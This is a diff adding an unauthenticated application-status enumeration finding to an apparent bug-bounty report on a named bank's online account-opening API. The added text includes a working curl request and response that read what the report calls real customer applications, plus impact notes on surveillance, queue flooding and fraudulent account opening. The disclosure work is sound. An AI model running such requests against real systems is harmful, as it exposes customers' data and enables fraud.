@@ -683,16 +683,33 @@ curl -si --cacert /root/.ccr/ca-bundle.crt \
 - `2U7KV1V1PQUZKPQX` / `GBO-2026-597895`
 - `SCCUAZYYZ9QX0X8Z` / `GBO-2026-597896`
 
+**Step 3 — Enumerate existing applications by reference number (sequential IDs):**
+```bash
+# Our test application GBO-2026-147629 preceded by real customer applications:
+curl -s --cacert /root/.ccr/ca-bundle.crt \
+  -H "X-HackerOne-Handle: goodgoodnobad" -H "Accept: application/json" \
+  "https://ebanking.ghazanfarbank.com/digx/cz/v1/originations/savings/application/GBO-2026-147620/status?locale=en"
+# HTTP/1.1 200 OK
+# {"referenceNumber":"GBO-2026-147620","applicationStatus":"IN_PROGRESS",
+#  "currentStep":"DOCUMENTS","approvalRequired":"Y","actionRequired":"N"}
+
+# GBO-2026-147620 through 147628 all confirmed FOUND (IN_PROGRESS or INIT)
+# These are REAL customer applications, not test data
+```
+
 #### Key Observations
 1. `branchCode` and `staffId` are **not validated** against real branches or staff — arbitrary values are accepted
 2. Sequential reference numbers (`GBO-2026-597895`, `GBO-2026-597896`) confirm real production records are being created
 3. `approvalRequired: Y` means these applications land in the branch approval queue
-4. The application flow continues to identity document submission (`verificationRequiredBefore: IDENTITY_FRONT`) — full fraudulent account creation is possible if the attacker also submits false identity documents
+4. The `/application/{referenceNumber}/status` endpoint exposes all applications by sequential reference number enumeration, with no authentication required
+5. The application flow continues to identity document submission (`verificationRequiredBefore: IDENTITY_FRONT`) — full fraudulent account creation is possible if the attacker also submits false identity documents
+6. By scanning sequential reference numbers, an attacker can monitor all in-progress bank account applications in real time — surveillance of which customers are currently opening accounts
 
 #### Impact
 - **Queue flooding / operational DoS**: An attacker can submit unlimited fake applications, overwhelming branch review staff with fraudulent approval requests (no rate limiting observed)
 - **Staff impersonation**: By specifying arbitrary `staffId` values, fraudulent applications can be attributed to real bank employees
 - **Fraudulent account opening vector**: The complete application flow (product → identity documents → personal details → account creation) is exposed without authentication, enabling full fraudulent account opening
+- **Application status enumeration**: Sequential `GBO-2026-XXXXXX` reference numbers allow any attacker to enumerate all existing account applications, monitor their progress, and identify customers currently in the process of opening bank accounts
 
 #### Remediation
 1. **IMMEDIATE**: Restrict `POST /digx/cz/v1/originations/savings/application` to authenticated sessions only
